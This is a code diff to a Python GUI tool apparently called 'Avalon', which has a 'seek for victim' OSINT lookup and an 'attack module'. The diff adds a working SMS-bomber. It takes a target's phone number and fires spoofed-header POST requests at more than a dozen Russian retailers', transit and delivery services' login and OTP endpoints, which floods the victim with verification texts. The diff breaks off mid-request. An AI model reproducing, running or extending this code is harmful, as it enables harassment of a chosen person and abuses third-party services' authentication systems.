@@ -10,7 +10,7 @@ from tkinter import ttk, scrolledtext, messagebox
 
 import logging
 
-import maigret 
+import maigret #C:\Users\Admin\AppData\Local\Programs\Python\Python313\Lib\site-packages\maigret
 
 from pathlib import Path
 
@@ -26,6 +26,8 @@ from holehe.modules.social_media.discord import discord
 from holehe.modules.social_media.instagram import instagram
 from holehe.modules.social_media.odnoklassniki import odnoklassniki
 
+import time
+
 
 import sys
 import os
@@ -37,7 +39,7 @@ if sys.executable.endswith('pythonw.exe') or not sys.stdout:
     sys.stderr = open(log_path, 'w', encoding='utf-8')
 
 def get_resource_path(relative_path):
-    
+    """Получить правильный путь к файлу как в разработке, так и в EXE-файле"""
     if getattr(sys, 'frozen', False):
         
         base_path = Path(sys._MEIPASS)
@@ -52,7 +54,7 @@ if getattr(sys, 'frozen', False):
     os.environ['MAIGRET_RESOURCES'] = str(resources_path)
 
 
-v = "Avalon v1.1.5"
+v = "Avalon v1.3"
 
 
 
@@ -304,9 +306,6 @@ def find_menu():
     fm.protocol("WM_DELETE_WINDOW", on_child_close)
     #root.bind("<Destroy>", lambda e: button.config(state='normal'))
 
-    
-
-
 find_button = tk.Button(root,text="seek for victim",padx=15,pady=5,fg="white",bg="gray",command=find_menu,font=('Segoe UI', 8,"bold"))#--------------------------------------- 1st main menu
 find_button.place(x=30,y=40)
 
@@ -320,6 +319,10 @@ def attack_menu():
     am.title("attack module")
     am.configure(bg="black")
     attack_button.config(state="disabled")
+    s = ttk.Style(am)
+    s.theme_use("clam")
+    s.configure("TFrame",font=('Segoe UI', 8,"bold"),background="#000000")
+
 
     notebook = ttk.Notebook(am)
     notebook.pack(fill='both', expand=True, padx=10, pady=10)
@@ -329,27 +332,722 @@ def attack_menu():
 
     Bemail = ttk.Frame(notebook)
     notebook.add(Bemail,text="email bomber")
-    inWork2_label = tk.Label(Bemail,text="this module  in progress(v???)",font=(30))
+    inWork2_label = tk.Label(Bemail,wraplength=300,foreground="white",font=('Segoe UI', 8,"bold"),background="black",text="this module  in progress(v???)")
     inWork2_label.pack(pady=40)
 
 
-    inWork_label = tk.Label(bomber,text="this module  in progress(v1.3+)",font=(30))
-    inWork_label.pack(pady=40)
+    #button entry label
+    def attack():
+        phone = enter_num.get()
+        info = tk.Label(bomber,wraplength=300,foreground="white",font=('Segoe UI', 8,"bold"),background="black",text="Processing...")
+        info.place(x=275,y=59)
+        try:
+            headers = {
+                'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
+                'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7',
+                'Accept-Language': 'ru-RU,ru;q=0.9,en-US;q=0.8,en;q=0.7',
+                'Accept-Encoding': 'gzip, deflate, br',
+                'Connection': 'keep-alive',
+                'Cache-Control': 'max-age=0',
+                'Sec-Ch-Ua': '"Not_A Brand";v="8", "Chromium";v="120", "Google Chrome";v="120"',
+                'Sec-Ch-Ua-Mobile': '?0',
+                'Sec-Ch-Ua-Platform': '"Windows"',
+                'Sec-Fetch-Dest': 'document',
+                'Sec-Fetch-Mode': 'navigate',
+                'Sec-Fetch-Site': 'none',
+                'Sec-Fetch-User': '?1',
+                'Upgrade-Insecure-Requests': '1',
+                'Referer': 'https://www.google.com/',
+                'DNT': '1',
+            }
+
+            url = "https://credit365-api-gateway.srv.mendep.ru/user"
+
+            payload = {
+
+            "ga_cid": "null",
+            "mobile_phone":phone,
+            "requested_amount":10000,
+            "requested_days":7,
+            "slug":"phone",
+            "target_url":"https://credit365.ru/?utm_source=organic"
+
+            }
+
+            response = requests.post(url, headers=headers,json=payload,timeout=5)
+            
+            if response.status_code == 200 :
+                output_text.insert(tk.END,f"success:{url}\n")
+            elif response.status_code == 201 :
+                output_text.insert(tk.END,f"success:{url}\n")
+            else: output_text.insert(tk.END,f"error:{response.status_code}\n")
+        except Exception as e:
+            output_text.insert(tk.END,f"unknown error:{e}\n")
+
+
+        try:
+            headers = {
+                'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
+                'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7',
+                'Accept-Language': 'ru-RU,ru;q=0.9,en-US;q=0.8,en;q=0.7',
+                'Accept-Encoding': 'gzip, deflate, br',
+                'Connection': 'keep-alive',
+                'Cache-Control': 'max-age=0',
+                'Sec-Ch-Ua': '"Not_A Brand";v="8", "Chromium";v="120", "Google Chrome";v="120"',
+                'Sec-Ch-Ua-Mobile': '?0',
+                'Sec-Ch-Ua-Platform': '"Windows"',
+                'Sec-Fetch-Dest': 'document',
+                'Sec-Fetch-Mode': 'navigate',
+                'Sec-Fetch-Site': 'none',
+                'Sec-Fetch-User': '?1',
+                'Upgrade-Insecure-Requests': '1',
+                'Referer': 'https://www.google.com/',
+                'DNT': '1',
+            }
+
+            url = "https://www.citilink.ru/graphql/"
+
+            payload = {
+
+            "phone":phone,
+            
+            "query":"mutation CreateAuthAction($input:ActionConfirm_CreateAuthActionConfirmationInput!){confirmation{__typename,createAuthActionConfirmation(input:$input){__typename,record{confirmation{__typename,id,resendTime},action},errors{... on ActionConfirm_CreateAuthActionConfirmationInternalError{__typename,message},... on ActionConfirm_CreateAuthActionConfirmationLimitExhaustedError{__typename,message},... on ActionConfirm_CreateAuthActionConfirmationIpMarkerNotFoundError{__typename,message},... on ActionConfirm_CreateAuthActionConfirmationUserIsBlocked{__typename,message},... on ActionConfirm_CreateAuthActionConfirmationCaptchaIncorrect{__typename,message}}}}}"
+            }
+
+            response = requests.post(url, headers=headers,data=payload,timeout=5)
+
+            if response.status_code == 200 :
+                output_text.insert(tk.END,f"success:{url}\n")
+            elif response.status_code == 201 :
+                output_text.insert(tk.END,f"success:{url}\n")
+            else: output_text.insert(tk.END,f"error:{response.status_code}\n")
+
+        except Exception as e:
+            output_text.insert(tk.END,f"unknown error:{e}\n")
+
+        try:
+            headers = {
+                'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
+                'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7',
+                'Accept-Language': 'ru-RU,ru;q=0.9,en-US;q=0.8,en;q=0.7',
+                'Accept-Encoding': 'gzip, deflate, br',
+                'Connection': 'keep-alive',
+                'Cache-Control': 'max-age=0',
+                'Sec-Ch-Ua': '"Not_A Brand";v="8", "Chromium";v="120", "Google Chrome";v="120"',
+                'Sec-Ch-Ua-Mobile': '?0',
+                'Sec-Ch-Ua-Platform': '"Windows"',
+                'Sec-Fetch-Dest': 'document',
+                'Sec-Fetch-Mode': 'navigate',
+                'Sec-Fetch-Site': 'none',
+                'Sec-Fetch-User': '?1',
+                'Upgrade-Insecure-Requests': '1',
+                'Referer': 'https://www.google.com/',
+                'DNT': '1',
+            }
+
+            url = "https://auth.mosmetro.ru/api/auth/login/otp"
+
+            payload = {
+
+                "login":phone,
+                "secret":"CfDJ8FKDW9D7sMJHh1dMb32iCQ70Fzy2OcfB8dOwmEzjR4mfsZTMXDZ7E1l5VafPMXn0FSWFnu3orUu6CvI_OHaGLyqRQLKaKrykKJK2Rds0pXvtFMFLyofGOFWQj1FNWURGqQ3BvrpBCa4eeEBVTgI_W7ETxgrriEmxbfyAAGpkpLKP7qdogFA2IvJfaeVkXEe9mA"
+            }
+            response = requests.post(url, headers=headers,json=payload,timeout=5)
+
+            if response.status_code == 200 :
+                output_text.insert(tk.END,f"success:{url}\n")
+            elif response.status_code == 201 :
+                output_text.insert(tk.END,f"success:{url}\n")
+            else: output_text.insert(tk.END,f"error:{response.status_code}\n")
+
+        except Exception as e:
+            output_text.insert(tk.END,f"unknown error:{e}\n")
+
+        try:
+            headers = {
+                'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
+                'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7',
+                'Accept-Language': 'ru-RU,ru;q=0.9,en-US;q=0.8,en;q=0.7',
+                'Accept-Encoding': 'gzip, deflate, br',
+                'Connection': 'keep-alive',
+                'Cache-Control': 'max-age=0',
+                'Sec-Ch-Ua': '"Not_A Brand";v="8", "Chromium";v="120", "Google Chrome";v="120"',
+                'Sec-Ch-Ua-Mobile': '?0',
+                'Sec-Ch-Ua-Platform': '"Windows"',
+                'Sec-Fetch-Dest': 'document',
+                'Sec-Fetch-Mode': 'navigate',
+                'Sec-Fetch-Site': 'none',
+                'Sec-Fetch-User': '?1',
+                'Upgrade-Insecure-Requests': '1',
+                'Referer': 'https://www.google.com/',
+                'DNT': '1',
+            }
+
+
+
+            url = "https://moscow.lenta.com/api-gateway/v1/auth/code/send"
+
+            payload = {
+
+            "acceptMarketingCommunications":False,
+
+            "phone":phone
+            }
+            response = requests.post(url,headers=headers,json=payload,allow_redirects=False,timeout=5)
+
+            if response.status_code == 200 :
+                output_text.insert(tk.END,f"success:{url}\n")
+            elif response.status_code == 201 :
+                output_text.insert(tk.END,f"success:{url}\n")
+            else: output_text.insert(tk.END,f"error:{response.status_code}\n")
+
+        except Exception as e:
+            output_text.insert(tk.END,f"unknown error:{e}\n")
+        try:
+            headers = {
+                'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
+                'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7',
+                'Accept-Language': 'ru-RU,ru;q=0.9,en-US;q=0.8,en;q=0.7',
+                'Accept-Encoding': 'gzip, deflate, br',
+                'Connection': 'keep-alive',
+                'Cache-Control': 'max-age=0',
+                'Sec-Ch-Ua': '"Not_A Brand";v="8", "Chromium";v="120", "Google Chrome";v="120"',
+                'Sec-Ch-Ua-Mobile': '?0',
+                'Sec-Ch-Ua-Platform': '"Windows"',
+                'Sec-Fetch-Dest': 'document',
+                'Sec-Fetch-Mode': 'navigate',
+                'Sec-Fetch-Site': 'none',
+                'Sec-Fetch-User': '?1',
+                'Upgrade-Insecure-Requests': '1',
+                'Referer': 'https://www.google.com/',
+                'DNT': '1',
+            }
+
+
+
+            url = "https://zdorov.ru/backend/api/customer/confirm"
+
+            payload = {
+
+            "deviceId":"null",
+
+            "phone":phone,
+            "term":2
+            }
+            response = requests.post(url,headers=headers,json=payload,timeout=5)
+
+            if response.status_code == 200 :
+                output_text.insert(tk.END,f"success:{url}\n")
+            elif response.status_code == 201 :
+                output_text.insert(tk.END,f"success:{url}\n")
+            else: output_text.insert(tk.END,f"error:{response.status_code}\n")
+
+        except Exception as e:
+            output_text.insert(tk.END,f"unknown error:{e}\n")
+        try:
+            headers = {
+                'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
+                'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7',
+                'Accept-Language': 'ru-RU,ru;q=0.9,en-US;q=0.8,en;q=0.7',
+                'Accept-Encoding': 'gzip, deflate, br',
+                'Connection': 'keep-alive',
+                'Cache-Control': 'max-age=0',
+                'Sec-Ch-Ua': '"Not_A Brand";v="8", "Chromium";v="120", "Google Chrome";v="120"',
+                'Sec-Ch-Ua-Mobile': '?0',
+                'Sec-Ch-Ua-Platform': '"Windows"',
+                'Sec-Fetch-Dest': 'document',
+                'Sec-Fetch-Mode': 'navigate',
+                'Sec-Fetch-Site': 'none',
+                'Sec-Fetch-User': '?1',
+                'Upgrade-Insecure-Requests': '1',
+                'Referer': 'https://www.google.com/',
+                'DNT': '1',
+            }
+
+
+
+            url = "https://auth.auto.ru/-/ajax/auth/publicApiAuthLoginOrRegister/"
+
+            payload = {
+                "phone":"+" + phone,
+                "retpath":"https://auto.ru/"
+                }        
+            response = requests.post(url,headers=headers,json=payload,timeout=5)
+
+
+            if response.status_code == 200 :
+                output_text.insert(tk.END,f"success:{url}\n")
+            elif response.status_code == 201 :
+                output_text.insert(tk.END,f"success:{url}\n")
+            else: output_text.insert(tk.END,f"error:{response.status_code}\n")
+        except Exception as e:
+            output_text.insert(tk.END,f"unknown error:{e}\n")
+        
+        try:
+            headers = {
+                'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
+                'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7',
+                'Accept-Language': 'ru-RU,ru;q=0.9,en-US;q=0.8,en;q=0.7',
+                'Accept-Encoding': 'gzip, deflate, br',
+                'Connection': 'keep-alive',
+                'Cache-Control': 'max-age=0',
+                'Sec-Ch-Ua': '"Not_A Brand";v="8", "Chromium";v="120", "Google Chrome";v="120"',
+                'Sec-Ch-Ua-Mobile': '?0',
+                'Sec-Ch-Ua-Platform': '"Windows"',
+                'Sec-Fetch-Dest': 'document',
+                'Sec-Fetch-Mode': 'navigate',
+                'Sec-Fetch-Site': 'none',
+                'Sec-Fetch-User': '?1',
+                'Upgrade-Insecure-Requests': '1',
+                'Referer': 'https://www.google.com/',
+                'DNT': '1',
+            }
+
+
+
+            url = "https://gate.leomax.ru/msbs/v1/siteapi/auth/authcode"
+
+            payload = {
+                "captcha":{},
+                "phone":"+" + phone
+                
+                }        
+            response = requests.post(url,headers=headers,json=payload,timeout=5)
+
+
+            if response.status_code == 200 :
+                output_text.insert(tk.END,f"success:{url}\n")
+            elif response.status_code == 201 :
+                output_text.insert(tk.END,f"success:{url}\n")
+            else: output_text.insert(tk.END,f"error:{response.status_code}\n")
+        except Exception as e:
+            output_text.insert(tk.END,f"unknown error:{e}\n")
+
+        try:
+            headers = {
+                'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
+                'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7',
+                'Accept-Language': 'ru-RU,ru;q=0.9,en-US;q=0.8,en;q=0.7',
+                'Accept-Encoding': 'gzip, deflate, br',
+                'Connection': 'keep-alive',
+                'Cache-Control': 'max-age=0',
+                'Sec-Ch-Ua': '"Not_A Brand";v="8", "Chromium";v="120", "Google Chrome";v="120"',
+                'Sec-Ch-Ua-Mobile': '?0',
+                'Sec-Ch-Ua-Platform': '"Windows"',
+                'Sec-Fetch-Dest': 'document',
+                'Sec-Fetch-Mode': 'navigate',
+                'Sec-Fetch-Site': 'none',
+                'Sec-Fetch-User': '?1',
+                'Upgrade-Insecure-Requests': '1',
+                'Referer': 'https://www.google.com/',
+                'DNT': '1',
+            }
+            url  = "https://kaliningrad.move.ru/api/v3/request_auth_code//"
+
+            payload = {
+                "phone":phone
+            }
+
+            response = requests.post(url,headers=headers,json=payload,timeout=5)
+
+            if response.status_code == 200 :
+                output_text.insert(tk.END,f"success:{url}\n")
+            elif response.status_code == 201 :
+                output_text.insert(tk.END,f"success:{url}\n")
+            else: output_text.insert(tk.END,f"error:{response.status_code}\n")
+        except Exception as e:
+            output_text.insert(tk.END,f"unknown error:{e}\n")
+        try:
+            headers = {
+                'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
+                'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7',
+                'Accept-Language': 'ru-RU,ru;q=0.9,en-US;q=0.8,en;q=0.7',
+                'Accept-Encoding': 'gzip, deflate, br',
+                'Connection': 'keep-alive',
+                'Cache-Control': 'max-age=0',
+                'Sec-Ch-Ua': '"Not_A Brand";v="8", "Chromium";v="120", "Google Chrome";v="120"',
+                'Sec-Ch-Ua-Mobile': '?0',
+                'Sec-Ch-Ua-Platform': '"Windows"',
+                'Sec-Fetch-Dest': 'document',
+                'Sec-Fetch-Mode': 'navigate',
+                'Sec-Fetch-Site': 'none',
+                'Sec-Fetch-User': '?1',
+                'Upgrade-Insecure-Requests': '1',
+                'Referer': 'https://www.google.com/',
+                'DNT': '1',
+            }
+            url  = "https://qlean.ru/widget-form/http/requestotp"
+
+            payload = {
+                "login":phone , 
+                "connection": 3 ,
+                "csrfToken":"8a4081a18c4bd8bd1bc7ee4deedb1bea4fc4adf1369743ffba06d0474b6c1ef9",
+                "send":1,
+                "userAgent":"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36",
+                "userType":1
+
+            }
+
+            response = requests.post(url,headers=headers,json=payload,timeout=5)
+
+            if response.status_code == 200 :
+                output_text.insert(tk.END,f"success:{url}\n")
+            elif response.status_code == 201 :
+                output_text.insert(tk.END,f"success:{url}\n")
+            else: output_text.insert(tk.END,f"error:{response.status_code}\n")
+        except Exception as e:
+            output_text.insert(tk.END,f"unknown error:{e}\n")
+            time.sleep(1)
+        try:
+            headers = {
+                        'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
+                        'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7',
+                        'Accept-Language': 'ru-RU,ru;q=0.9,en-US;q=0.8,en;q=0.7',
+                        'Accept-Encoding': 'gzip, deflate, br',
+                        'Connection': 'keep-alive',
+                        'Cache-Control': 'max-age=0',
+                        'Sec-Ch-Ua': '"Not_A Brand";v="8", "Chromium";v="120", "Google Chrome";v="120"',
+                        'Sec-Ch-Ua-Mobile': '?0',
+                        'Sec-Ch-Ua-Platform': '"Windows"',
+                        'Sec-Fetch-Dest': 'document',
+                        'Sec-Fetch-Mode': 'navigate',
+                        'Sec-Fetch-Site': 'none',
+                        'Sec-Fetch-User': '?1',
+                        'Upgrade-Insecure-Requests': '1',
+                        'Referer': 'https://www.google.com/',
+                        'DNT': '1',
+            }
+            url  = "https://farshburger.ru/api/auth/mobileId/start"
+
+            payload = {
+                "phone":phone
+
+            }
+
+            response = requests.post(url,headers=headers,json=payload,timeout=5)
+
+            if response.status_code == 200 :
+                output_text.insert(tk.END,f"success:{url}\n")
+            elif response.status_code == 201 :
+                output_text.insert(tk.END,f"success:{url}\n")
+            else: output_text.insert(tk.END,f"error:{response.status_code}\n")
+        except Exception as e:
+            output_text.insert(tk.END,f"unknown error:{e}\n")
+            time.sleep(1)
+        try:
+            headers = {
+                    'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
+                    'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7',
+                    'Accept-Language': 'ru-RU,ru;q=0.9,en-US;q=0.8,en;q=0.7',
+                    'Accept-Encoding': 'gzip, deflate, br',
+                    'Connection': 'keep-alive',
+                    'Cache-Control': 'max-age=0',
+                    'Sec-Ch-Ua': '"Not_A Brand";v="8", "Chromium";v="120", "Google Chrome";v="120"',
+                    'Sec-Ch-Ua-Mobile': '?0',
+                    'Sec-Ch-Ua-Platform': '"Windows"',
+                    'Sec-Fetch-Dest': 'document',
+                    'Sec-Fetch-Mode': 'navigate',
+                    'Sec-Fetch-Site': 'none',
+                    'Sec-Fetch-User': '?1',
+                    'Upgrade-Insecure-Requests': '1',
+                    'Referer': 'https://www.google.com/',
+                    'DNT': '1',
+            }
+            url  = "https://sloy-delivery.ru/api/auth/mobileId/start"
+
+            payload = {
+                "phone":phone
+
+            }
+
+            response = requests.post(url,headers=headers,json=payload,timeout=5)
+
+            if response.status_code == 200 :
+                output_text.insert(tk.END,f"success:{url}\n")
+            elif response.status_code == 201 :
+                output_text.insert(tk.END,f"success:{url}\n")
+            else: output_text.insert(tk.END,f"error:{response.status_code}\n")
+        except Exception as e:
+            output_text.insert(tk.END,f"unknown error:{e}\n")
+            time.sleep(1)
+        try:
+            headers = {
+                'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
+                'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7',
+                'Accept-Language': 'ru-RU,ru;q=0.9,en-US;q=0.8,en;q=0.7',
+                'Accept-Encoding': 'gzip, deflate, br',
+                'Connection': 'keep-alive',
+                'Cache-Control': 'max-age=0',
+                'Sec-Ch-Ua': '"Not_A Brand";v="8", "Chromium";v="120", "Google Chrome";v="120"',
+                'Sec-Ch-Ua-Mobile': '?0',
+                'Sec-Ch-Ua-Platform': '"Windows"',
+                'Sec-Fetch-Dest': 'document',
+                'Sec-Fetch-Mode': 'navigate',
+                'Sec-Fetch-Site': 'none',
+                'Sec-Fetch-User': '?1',
+                'Upgrade-Insecure-Requests': '1',
+                'Referer': 'https://www.google.com/',
+                'DNT': '1',
+            }
+            url  = "https://sample-coffee.ru/api/auth/mobileId/start"
+
+            payload = {
+                "phone":phone
+
+            }
+
+            response = requests.post(url,headers=headers,json=payload,timeout=5)
+
+            if response.status_code == 200 :
+                output_text.insert(tk.END,f"success:{url}\n")
+            elif response.status_code == 201 :
+                output_text.insert(tk.END,f"success:{url}\n")
+            else: output_text.insert(tk.END,f"error:{response.status_code}\n")
+            time.sleep(1)
+        except Exception as e:
+            output_text.insert(tk.END,f"unknown error:{e}\n")
+        try:
+            headers = {
+            'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
+            'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7',
+            'Accept-Language': 'ru-RU,ru;q=0.9,en-US;q=0.8,en;q=0.7',
+            'Accept-Encoding': 'gzip, deflate, br',
+            'Connection': 'keep-alive',
+            'Cache-Control': 'max-age=0',
+            'Sec-Ch-Ua': '"Not_A Brand";v="8", "Chromium";v="120", "Google Chrome";v="120"',
+            'Sec-Ch-Ua-Mobile': '?0',
+            'Sec-Ch-Ua-Platform': '"Windows"',
+            'Sec-Fetch-Dest': 'document',
+            'Sec-Fetch-Mode': 'navigate',
+            'Sec-Fetch-Site': 'none',
+            'Sec-Fetch-User': '?1',
+            'Upgrade-Insecure-Requests': '1',
+            'Referer': 'https://www.google.com/',
+            'DNT': '1',
+            }
+            url = "https://portfood.ru/api/auth/mobileId/start"
+        
+            payload = {
+            "phone":phone
+            }
+        
+
+            response = requests.post(url,headers=headers,json=payload,timeout=5)
+
+            if response.status_code == 200 :
+                output_text.insert(tk.END,f"success:{url}\n")
+            elif response.status_code == 201 :
+                output_text.insert(tk.END,f"success:{url}\n")
+            else: output_text.insert(tk.END,f"error:{response.status_code}\n")
+        except Exception as e:
+            output_text.insert(tk.END,f"unknown error:{e}\n")
+        try:
+            headers = {
+            'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
+            'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7',
+            'Accept-Language': 'ru-RU,ru;q=0.9,en-US;q=0.8,en;q=0.7',
+            'Accept-Encoding': 'gzip, deflate, br',
+            'Connection': 'keep-alive',
+            'Cache-Control': 'max-age=0',
+            'Sec-Ch-Ua': '"Not_A Brand";v="8", "Chromium";v="120", "Google Chrome";v="120"',
+            'Sec-Ch-Ua-Mobile': '?0',
+            'Sec-Ch-Ua-Platform': '"Windows"',
+            'Sec-Fetch-Dest': 'document',
+            'Sec-Fetch-Mode': 'navigate',
+            'Sec-Fetch-Site': 'none',
+            'Sec-Fetch-User': '?1',
+            'Upgrade-Insecure-Requests': '1',
+            'Referer': 'https://www.google.com/',
+            'DNT': '1',
+            }
+            url = "https://vaffel.ru/api/auth/mobileId/start"
+        
+            payload = {
+            "phone":phone
+            }
+        
+
+            response = requests.post(url,headers=headers,json=payload,timeout=5)
+
+            if response.status_code == 200 :
+                output_text.insert(tk.END,f"success:{url}\n")
+            elif response.status_code == 201 :
+                output_text.insert(tk.END,f"success:{url}\n")
+            else: output_text.insert(tk.END,f"error:{response.status_code}\n")
+        except Exception as e:
+            output_text.insert(tk.END,f"unknown error:{e}\n")
+        try:
+            headers = {
+                    'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
+                    'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7',
+                    'Accept-Language': 'ru-RU,ru;q=0.9,en-US;q=0.8,en;q=0.7',
+                    'Accept-Encoding': 'gzip, deflate, br',
+                    'Connection': 'keep-alive',
+                    'Cache-Control': 'max-age=0',
+                    'Sec-Ch-Ua': '"Not_A Brand";v="8", "Chromium";v="120", "Google Chrome";v="120"',
+                    'Sec-Ch-Ua-Mobile': '?0',
+                    'Sec-Ch-Ua-Platform': '"Windows"',
+                    'Sec-Fetch-Dest': 'document',
+                    'Sec-Fetch-Mode': 'navigate',
+                    'Sec-Fetch-Site': 'none',
+                    'Sec-Fetch-User': '?1',
+                    'Upgrade-Insecure-Requests': '1',
+                    'Referer': 'https://www.google.com/',
+                    'DNT': '1',
+            }
+            url  = "https://zdrastecafe.ru/api/auth/mobileId/start"
+
+            payload = {
+                "phone":phone
+
+            }
+
+            response = requests.post(url,headers=headers,json=payload,timeout=5)
+
+            if response.status_code == 200 :
+                output_text.insert(tk.END,f"success:{url}\n")
+            elif response.status_code == 201 :
+                output_text.insert(tk.END,f"success:{url}\n")
+            else: output_text.insert(tk.END,f"error:{response.status_code}\n")
+        except Exception as e:
+            output_text.insert(tk.END,f"unknown error:{e}\n")
+            time.sleep(1)
+        try:
+            headers = {
+                    'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
+                    'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7',
+                    'Accept-Language': 'ru-RU,ru;q=0.9,en-US;q=0.8,en;q=0.7',
+                    'Accept-Encoding': 'gzip, deflate, br',
+                    'Connection': 'keep-alive',
+                    'Cache-Control': 'max-age=0',
+                    'Sec-Ch-Ua': '"Not_A Brand";v="8", "Chromium";v="120", "Google Chrome";v="120"',
+                    'Sec-Ch-Ua-Mobile': '?0',
+                    'Sec-Ch-Ua-Platform': '"Windows"',
+                    'Sec-Fetch-Dest': 'document',
+                    'Sec-Fetch-Mode': 'navigate',
+                    'Sec-Fetch-Site': 'none',
+                    'Sec-Fetch-User': '?1',
+                    'Upgrade-Insecure-Requests': '1',
+                    'Referer': 'https://www.google.com/',
+                    'DNT': '1',
+            }
+            url  = "https://chitodostavka.ru//api/auth/mobileId/start"
+
+            payload = {
+                "phone":phone
+
+            }
+
+            response = requests.post(url,headers=headers,json=payload,timeout=5)
+
+            if response.status_code == 200 :
+                output_text.insert(tk.END,f"success:{url}\n")
+            elif response.status_code == 201 :
+                output_text.insert(tk.END,f"success:{url}\n")
+            else: output_text.insert(tk.END,f"error:{response.status_code}\n")
+        except Exception as e:
+            output_text.insert(tk.END,f"unknown error:{e}\n")
+            time.sleep(1)
+        try:
+            headers = {
+                    'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
+                    'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7',
+                    'Accept-Language': 'ru-RU,ru;q=0.9,en-US;q=0.8,en;q=0.7',
+                    'Accept-Encoding': 'gzip, deflate, br',
+                    'Connection': 'keep-alive',
+                    'Cache-Control': 'max-age=0',
+                    'Sec-Ch-Ua': '"Not_A Brand";v="8", "Chromium";v="120", "Google Chrome";v="120"',
+                    'Sec-Ch-Ua-Mobile': '?0',
+                    'Sec-Ch-Ua-Platform': '"Windows"',
+                    'Sec-Fetch-Dest': 'document',
+                    'Sec-Fetch-Mode': 'navigate',
+                    'Sec-Fetch-Site': 'none',
+                    'Sec-Fetch-User': '?1',
+                    'Upgrade-Insecure-Requests': '1',
+                    'Referer': 'https://www.google.com/',
+                    'DNT': '1',
+            }
